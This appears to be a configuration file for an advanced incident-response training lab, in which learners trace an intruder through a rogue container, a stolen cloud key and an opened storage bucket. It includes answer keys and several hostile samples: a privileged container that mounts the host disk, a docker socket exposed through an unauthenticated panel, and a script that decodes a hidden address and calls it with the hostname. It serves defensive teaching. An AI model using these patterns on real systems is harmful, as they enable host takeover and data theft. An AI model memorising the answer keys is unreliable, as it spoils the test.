@@ -1,0 +1,429 @@
+schema_version: 1
+id: 16-case-file
+title: "Case file: the open door"
+summary: A strange container, a stolen key, and manifests that anybody can read. Follow one intruder through containers, a virtual machine and the cloud, and close every door.
+track: core
+difficulty: advanced
+estimated_minutes: 75
+tags:
+- incident-response
+- containers
+- virtual-machines
+- cloud
+- evidence
+objectives:
+- Find a container that does not belong there
+- Save evidence before you clean up
+- Follow a stolen key into the cloud
+- Look at a strange program in an isolated machine
+- Repair the cause, and write a short report
+standards:
+  nist:
+  - SP 800-61
+  - SP 800-190
+  mitre_attack:
+  - T1610
+  - T1611
+  - T1552.001
+  - T1078.004
+  - T1530
+  cis:
+  - Control 8
+  - Control 17
+lesson: lesson.md
+desktop:
+  machine: linux
+  kits:
+  - containers
+  - vmm
+  - cloud
+  world:
+    admin: true
+  apps:
+  - terminal
+  - console
+  - slipway
+  - boxview
+  - report
+  - guide
+  open:
+  - terminal
+  banner: false
+  notify:
+    title: Case 0718
+    body: "From Priya: somebody has opened our manifests for the whole world, and our cloud account shows a strange address. Lena says that files01 has been slow since last night. You have written permission for files01, the lab machine and the cloud account. Find out what happened, stop it, and write the report."
+    icon: report
+  files:
+  - path: /home/learner/board/compose.yaml
+    content: "# The berth board\nservices:\n  web:\n    image: nginx:1.27-alpine\n    ports:\n      - \"8080:80\"\n    restart: unless-stopped\n  api:\n    image: registry.harbourline.lab/berth-api:1.5\n    restart: unless-stopped\n  # Marcus: a page to click containers. Only for a test!\n  panel:\n    image: alpine:3.20\n    command: sh -c \"cat /etc/panel.log; sleep 999999\"\n    ports:\n      - \"9000:9000\"\n    volumes:\n      - /var/run/docker.sock:/var/run/docker.sock\n      - ./panel.log:/etc/panel.log:ro\n"
+  - path: /home/learner/board/panel.log
+    content: "2026-11-17 08:00:02 panel 0.9 listening on 0.0.0.0:9000, no password set\n2026-11-17 08:03:40 GET /containers from 10.20.4.66 200\n2026-11-17 21:58:19 GET /containers from 198.51.100.201 200\n2026-11-17 21:59:02 POST /containers/create from 198.51.100.201 201 name=sys-cache privileged=true\n2026-11-17 21:59:03 POST /containers/sys-cache/start from 198.51.100.201 204\n2026-11-17 22:20:47 GET /containers from 198.51.100.201 200\n"
+  - path: /home/ops/.skerry/credentials
+    owner: ops
+    mode: '600'
+    content: "[default]\naccess_key_id = SKAK5YNC0PS7MANIF3ST\nsecret_access_key = h2NfVw9RzLq4TsYb6KcGx8PmDj3EaUu7QiXo1BvC\n"
+  docker:
+    images:
+    - "nginx:1.27-alpine"
+    - "alpine:3.20"
+    - "registry.harbourline.lab/berth-api:1.5"
+    run:
+    - docker compose -f /home/learner/board/compose.yaml up -d
+    - "docker run -d --name sys-cache --privileged --restart always -v /:/host alpine:3.20 sh -c \"echo -e '22:00:11 reading /host/etc/hostname: files01\\n22:00:12 reading /host/home/ops/.ssh: no keys\\n22:00:14 found /host/home/ops/.skerry/credentials\\n22:00:15 sent 1 file to 198.51.100.201'; sleep 999999\""
+    ago: 1
+  vmm:
+    machines:
+    - name: labbox
+      os: ubuntu
+      cpu: 2
+      mem: 2048
+      disk: 20
+      mode: nat
+      state: running
+      note: For looking at strange files
+      files:
+      - path: /home/learner/sample/tide-fix.sh
+        mode: '755'
+        age: 0.1
+        content: "#!/bin/bash\n# Training sample for Shell School. It asks for a page, and does nothing else.\necho \"tide-fix 2.1, checking the tides ...\"\nH=$(echo OTkuMzExLjAuMzAy | base64 -d | rev)\ncurl -s -m 2 \"http://$H/tides?from=$(hostname)\" || echo \"no connection to $H\"\n"
+      - path: /home/learner/sample/where-from.txt
+        age: 0.1
+        content: "Lena found this in the folder /tmp of files01 this morning.\n"
+  cloud:
+    users:
+    - name: learner
+      policies:
+      - AdministratorAccess
+      mfa: true
+      console: true
+      last: 0
+      keys:
+      - age: 12
+        used: 1
+    - name: ops
+      policies:
+      - AdministratorAccess
+      mfa: true
+      console: true
+      last: 2
+    - name: marcus
+      policies:
+      - ComputeFullAccess
+      mfa: true
+      console: true
+      last: 1
+    - name: sync
+      policies:
+      - sync-manifests
+      keys:
+      - id: SKAK5YNC0PS7MANIF3ST
+        secret: h2NfVw9RzLq4TsYb6KcGx8PmDj3EaUu7QiXo1BvC
+        age: 70
+        used: 0
+    policies:
+    - name: sync-manifests
+      desc: Copies the manifests, and a bit more
+      age: 70
+      doc:
+        Version: '2024-05-01'
+        Statement:
+        - Effect: Allow
+          Action:
+          - "storage:*"
+          - "network:*"
+          Resource: '*'
+    sgs:
+    - name: web-sg
+      desc: Tide page
+      in:
+      - 22 203.0.113.20/32
+      - 80 0.0.0.0/0
+      - 22 198.51.100.201/32
+    instances:
+    - name: tide-web
+      type: s1.small
+      sgs:
+      - web-sg
+      web: "<h1>Tides</h1>\n"
+      age: 210
+      encrypted: true
+    buckets:
+    - name: harbourline-manifests
+      block: false
+      versioning: true
+      policy:
+        Version: '2024-05-01'
+        Statement:
+        - Effect: Allow
+          Principal: '*'
+          Action: "storage:GetObject"
+          Resource: "srn:skerry:storage:::harbourline-manifests/*"
+      objects:
+      - key: 2026-11/aurora.csv
+        body: "ship,container,contents\nAurora,HBLU 204417,coffee\n"
+        age: 3
+      - key: 2026-11/skua.csv
+        body: "ship,container,contents\nSkua,HBLU 100391,machine parts\n"
+        age: 1
+    - name: harbourline-docs
+      objects:
+      - key: readme.txt
+        body: "Documents of Harbourline\n"
+    - name: harbourline-logs
+      objects:
+      - key: audit/2026-11-17.json.gz
+        size: 31877
+        age: 1
+    budgets:
+    - name: monthly
+      limit: 100
+    events:
+    - t: "2026-11-17 02:00:03"
+      user: sync
+      key: SKAK5YNC0PS7MANIF3ST
+      service: storage
+      op: PutObject
+      res: "srn:skerry:storage:::harbourline-manifests/2026-11/skua.csv"
+    - t: "2026-11-17 09:12:40"
+      user: ops
+      service: compute
+      op: CreateTags
+      agent: console.skerry.example
+    - t: "2026-11-17 22:04:51"
+      user: sync
+      key: SKAK5YNC0PS7MANIF3ST
+      service: identity
+      op: GetCallerIdentity
+      ip: 198.51.100.201
+    - t: "2026-11-17 22:05:20"
+      user: sync
+      key: SKAK5YNC0PS7MANIF3ST
+      service: storage
+      op: ListBuckets
+      ip: 198.51.100.201
+    - t: "2026-11-17 22:06:02"
+      user: sync
+      key: SKAK5YNC0PS7MANIF3ST
+      service: identity
+      op: CreateUser
+      ip: 198.51.100.201
+      params:
+        userName: backup2
+      err: AccessDenied
+      msg: "User is not authorized to perform: identity:CreateUser"
+    - t: "2026-11-17 22:07:33"
+      user: sync
+      key: SKAK5YNC0PS7MANIF3ST
+      service: storage
+      op: DeletePublicAccessBlock
+      ip: 198.51.100.201
+      params:
+        bucket: harbourline-manifests
+      res: "srn:skerry:storage:::harbourline-manifests"
+    - t: "2026-11-17 22:07:58"
+      user: sync
+      key: SKAK5YNC0PS7MANIF3ST
+      service: storage
+      op: PutBucketPolicy
+      ip: 198.51.100.201
+      params:
+        bucket: harbourline-manifests
+      res: "srn:skerry:storage:::harbourline-manifests"
+    - t: "2026-11-17 22:11:15"
+      user: sync
+      key: SKAK5YNC0PS7MANIF3ST
+      service: network
+      op: AuthorizeSecurityGroupIngress
+      ip: 198.51.100.201
+      params:
+        groupName: web-sg
+        protocol: tcp
+        port: '22'
+        cidr: 198.51.100.201/32
+report:
+  title: Incident report, case 0718
+  intro: One page for Priya. Short, and only what you can prove.
+  fields:
+  - label: How did the intruder get in?
+    options:
+    - With a guessed password
+    - Through the panel on port 9000
+    - Through a hole in nginx
+    - With an e-mail
+    accept:
+    - Through the panel on port 9000
+    wrong: Read the logs of the panel. Who created the container sys-cache?
+  - label: From which address?
+    placeholder: x.x.x.x
+    accept:
+    - 198.51.100.201
+    wrong: It is in the logs of the panel, and in the audit log of the cloud.
+  - label: Why could a container read files of files01?
+    options:
+    - The whole disk was mounted in it
+    - It guessed the password of root
+    - Containers can always do that
+    - The image was too old
+    accept:
+    - The whole disk was mounted in it
+    wrong: Look at the mounts of sys-cache in your notes, or in the lesson of lab 11.
+  - label: Which cloud user was misused?
+    placeholder: name
+    accept:
+    - sync
+    wrong: Whose key was in the stolen file? The audit log has the name.
+  - label: Since when were the manifests open? Time in UTC
+    help: 17 November, hour and minute. Look for PutBucketPolicy.
+    placeholder: "hh:mm"
+    accept:
+    - "22:07"
+    - "22:07:58"
+    - "22:08"
+    wrong: The audit log has the time of PutBucketPolicy.
+  - label: What prevents it next time?
+    options:
+    - A longer password for Lena
+    - A new logo
+    - No docker socket in containers, no open panels, and small rights for keys
+    - Switching the cloud off at night
+    accept:
+    - No docker socket in containers, no open panels, and small rights for keys
+    wrong: Which three mistakes made this possible?
+  success: Case closed. You have followed one person through three kinds of machines, and closed every door behind them.
+checks:
+- id: strange
+  title: Start on files01. The project in `~/board` describes three containers, but more are running. Which one does not belong there?
+  type: answer_submitted
+  prompt: Name
+  accept:
+  - sys-cache
+  verify: docker ps --format '{{.Names}}' | grep -v ^board
+- id: mount
+  title: What makes this container so dangerous? Which folder of files01 is mounted in it?
+  type: answer_submitted
+  prompt: Folder
+  accept:
+  - /
+  - "/:/host"
+  - the whole disk
+  - root
+  - / (the whole disk)
+  verify: docker inspect -f '{{range .Mounts}}{{.Source}}{{end}}' sys-cache
+- id: loot
+  title: Its logs tell what it did last night. Which file of files01 did it send away?
+  detail: Give the path as it is on files01.
+  type: answer_submitted
+  prompt: Full path
+  accept:
+  - /home/ops/.skerry/credentials
+  - /host/home/ops/.skerry/credentials
+  verify: docker logs sys-cache 2>&1 | grep -o '/home/ops/.skerry/credentials'
+- id: save
+  title: Evidence first. Save the logs of `sys-cache` and its full description from `docker inspect` in `~/evidence/`
+  type: simulated_state
+  condition: "savedLike(/home/learner/evidence, /sent 1 file/) && savedLike(/home/learner/evidence, /\"Privileged\": true/)"
+- id: stop
+  title: Now remove `sys-cache`
+  type: simulated_state
+  condition: nobox(sys-cache)
+- id: key
+  title: The stolen file holds a key for the cloud account. Make it useless
+  type: simulated_state
+  condition: keyoff(SKAK5YNC0PS7MANIF3ST)
+- id: denied
+  title: Read in the audit log what the intruder did with it. One attempt failed. Which operation was it?
+  type: answer_submitted
+  prompt: Event name
+  accept:
+  - createuser
+  - create-user
+  - create user
+  verify: skerry audit lookup-events --lookup-attributes AttributeKey=ErrorCode,AttributeValue=AccessDenied --query 'Events[-1].EventName' --output text
+- id: bucket
+  title: Two attempts worked. The first opened a bucket for the whole world. Close it again, with all four settings
+  type: simulated_state
+  condition: bucketprivate(harbourline-manifests) && bucketblock(harbourline-manifests)
+- id: rule
+  title: The second opened a door to a server, only for the intruder. Take this rule away
+  type: simulated_state
+  condition: unruled(web-sg, 22, 198.51.100.201/32) && ruled(web-sg, 22, 203.0.113.20/32) && worldopen(tide-web, 80)
+- id: small
+  title: "The key belongs to the user `sync`, who only copies manifests. Change the policy `sync-manifests`, so that it allows only `storage:PutObject` into `harbourline-manifests`"
+  type: simulated_state
+  condition: "can(sync, storage:PutObject, srn:skerry:storage:::harbourline-manifests/2026-12/x.csv) && cannot(sync, storage:PutBucketPolicy, srn:skerry:storage:::harbourline-manifests) && cannot(sync, storage:PutObject, srn:skerry:storage:::harbourline-docs/x) && cannot(sync, network:AuthorizeSecurityGroupIngress)"
+- id: origin
+  title: "Back to the beginning: who started `sys-cache`? Read the logs of the other containers. Which one took the order from the internet?"
+  type: answer_submitted
+  prompt: Container or service
+  accept:
+  - panel
+  - board-panel-1
+  verify: for c in $(docker ps --format '{{.Names}}'); do docker logs $c 2>&1 | grep -q 'name=sys-cache' && echo $c; done
+- id: fix
+  title: Take the service `panel` out of `~/board/compose.yaml`, and bring the project up again, so that the panel is gone and the board still runs
+  type: simulated_state
+  condition: nobox(board-panel-1) && running(board-web-1) && running(board-api-1) && !has(/home/learner/board/compose.yaml, /docker\.sock/)
+- id: isolate
+  title: "Lena found a strange program on files01, and has put it into the virtual machine `labbox`. Before you touch it: cut the machine off from every network, and take a snapshot `clean`"
+  type: simulated_state
+  condition: vmLike(labbox, nics.0.mode, /^(none|intnet)$/) && vmsnap(labbox, clean)
+- id: sample
+  title: Run `~/sample/tide-fix.sh` in `labbox`. To which address does it want to talk?
+  type: answer_submitted
+  prompt: Address
+  accept:
+  - 203.0.113.99
+  verify:
+  - slipway controlvm labbox nic1 null
+  - '[vmwin] bash ~/sample/tide-fix.sh 2>/dev/null | tail -1 | awk ''{print $NF}'''
+- id: report
+  title: Write the report for Priya
+  type: simulated_state
+  condition: report.ok
+flags: []
+quiz:
+- id: q1
+  prompt: Why do you save logs and settings before you remove a container?
+  options:
+  - It saves disk space
+  - They are gone together with the container, and you need them to understand what happened
+  - Docker asks for it
+  - To start it again later
+  correct: 1
+  explanation: Evidence first, then clean up. In a serious case, you would also save its files, with docker export.
+- id: q2
+  prompt: Which order is right?
+  options:
+  - Report, contain, repair, look
+  - Repair everything, then look at the logs
+  - Contain, find all doors, repair the cause, report
+  - Switch off all computers
+  correct: 2
+  explanation: First stop the damage. But do not forget to look for other doors, before you say that it is over.
+- id: q3
+  prompt: The intruder tried CreateUser, and got AccessDenied. What does that show?
+  options:
+  - Fewer rights make a break-in smaller
+  - The key was wrong
+  - The cloud was down
+  - Nothing
+  correct: 0
+  explanation: The policy of sync was too large, but it had no rights for Identity. So there was no second user to find.
+- id: q4
+  prompt: Why was it a bad idea to run the strange program on files01?
+  options:
+  - It is too slow there
+  - It has no graphics card
+  - The program needs Ubuntu
+  - It could do on files01 whatever your user can do, and nobody can turn that back
+  correct: 3
+  explanation: In an isolated machine with a snapshot, it can talk to nobody, and one click removes all its traces.
+- id: q5
+  prompt: A page to manage containers is really needed. What makes it much safer?
+  options:
+  - Another port
+  - Only reachable from files01 or the VPN, with a login, and kept up to date
+  - A nicer design
+  - A bigger server
+  correct: 1
+  explanation: Whoever reaches such a page is root on the host. So only administrators may reach it, and they have to prove who they are.
